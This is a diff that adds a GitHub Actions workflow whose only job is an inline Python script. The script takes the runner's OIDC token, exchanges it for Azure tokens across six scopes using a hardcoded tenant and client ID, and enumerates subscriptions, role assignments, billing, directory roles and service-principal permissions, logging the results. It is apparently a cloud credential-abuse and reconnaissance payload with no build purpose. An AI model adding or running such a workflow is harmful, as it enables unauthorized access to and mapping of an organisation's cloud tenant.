@@ -1,0 +1,92 @@
+name: ul-azo
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: azo
+        run: |
+          python3 - <<'PY'
+          import json,os,base64,urllib.request,urllib.parse,urllib.error
+          def post(url,data,headers=None,timeout=30):
+              req=urllib.request.Request(url,data=urllib.parse.urlencode(data).encode(),headers=headers or {},method='POST')
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status, r.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode('utf-8','replace')
+              except Exception as e:
+                  return 0, repr(e)
+          def get(url,tok,timeout=30):
+              req=urllib.request.Request(url,headers={'Authorization':'Bearer '+tok})
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status, r.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode('utf-8','replace')
+              except Exception as e:
+                  return 0, repr(e)
+          def jwtd(t):
+              p=t.split('.')[1]; p+='='*(-len(p)%4)
+              return json.loads(base64.urlsafe_b64decode(p))
+          RU=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']; RT=os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']
+          st,body=post(RU+'&audience=api://AzureADTokenExchange',{},headers={'Authorization':'bearer '+RT})
+          print('IDTOK_REQ',st)
+          if st!=200:
+              print('IDTOK_ERR',body[:300]); raise SystemExit(0)
+          tok=json.loads(body)['value']
+          c=jwtd(tok)
+          print('IDTOK_CLAIMS',json.dumps({k:c.get(k) for k in ['sub','aud','iss','repository','ref','environment','event_name','sha']}))
+          TEN=os.environ.get('AZ_TENANT','bea6c11a-f807-44d9-bb68-141b394d5bb6')
+          CLI=os.environ.get('AZ_CLIENT','a67c74ac-4b82-419d-9388-169fb5ecbfd6')
+          scopes=['https://management.azure.com/.default','https://graph.microsoft.com/.default','https://vault.azure.net/.default','https://storage.azure.com/.default','https://database.windows.net/.default','https://management.core.windows.net/.default']
+          toks={}
+          for sc in scopes:
+              st,b=post('https://login.microsoftonline.com/'+TEN+'/oauth2/v2.0/token',{
+                  'grant_type':'client_credentials','client_id':CLI,
+                  'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',
+                  'client_assertion':tok,'scope':sc})
+              if st==200:
+                  t=json.loads(b)['access_token']; toks[sc]=t
+                  cc=jwtd(t)
+                  print('SCOPE',sc,'code',200,'toklen',len(t),'claims',json.dumps({k:cc.get(k) for k in ['oid','appid','tid','idtyp','roles','scp']}))
+              else:
+                  try: e=json.loads(b)
+                  except Exception: e={'raw':b[:200]}
+                  print('SCOPE',sc,'code',st,'err',e.get('error'),'desc',str(e.get('error_description'))[:200])
+          arm=toks.get('https://management.azure.com/.default')
+          if arm:
+              eps=[
+                'https://management.azure.com/subscriptions?api-version=2022-12-01',
+                'https://management.azure.com/tenants?api-version=2022-12-01',
+                'https://management.azure.com/providers/Microsoft.Management/managementGroups?api-version=2021-04-01',
+                'https://management.azure.com/providers/Microsoft.Authorization/roleDefinitions?api-version=2022-04-01',
+                'https://management.azure.com/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01',
+                'https://management.azure.com/providers/Microsoft.Authorization/permissions?api-version=2022-04-01',
+                'https://management.azure.com/providers/Microsoft.Billing/billingAccounts?api-version=2020-05-01',
+                'https://management.azure.com/providers/Microsoft.ResourceGraph/resources?api-version=2021-03-01',
+              ]
+              for u in eps:
+                  st,b=get(u,arm)
+                  print('ARM',u.split('?')[0],'code',st,'body',b[:600].replace('\n',' '))
+          gt=toks.get('https://graph.microsoft.com/.default')
+          if gt:
+              oc=jwtd(gt).get('oid')
+              geps=[
+                'https://graph.microsoft.com/v1.0/organization',
+                'https://graph.microsoft.com/v1.0/servicePrincipals?%24filter=appId%20eq%20%27'+CLI+'%27',
+                'https://graph.microsoft.com/v1.0/directoryRoles',
+                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignments',
+                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/appRoleAssignedTo',
+                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/owners',
+                'https://graph.microsoft.com/v1.0/servicePrincipals/'+str(oc)+'/memberOf',
+                'https://graph.microsoft.com/v1.0/applications?%24filter=appId%20eq%20%27'+CLI+'%27',
+                'https://graph.microsoft.com/v1.0/oauth2PermissionGrants?%24filter=clientId%20eq%20%27'+str(oc)+'%27',
+              ]
+              for u in geps:
+                  st,b=get(u,gt)
+                  print('GRAPH',u.split('?')[0],'code',st,'body',b[:600].replace('\n',' '))
+          print('AOZ-DONE')
+          PY
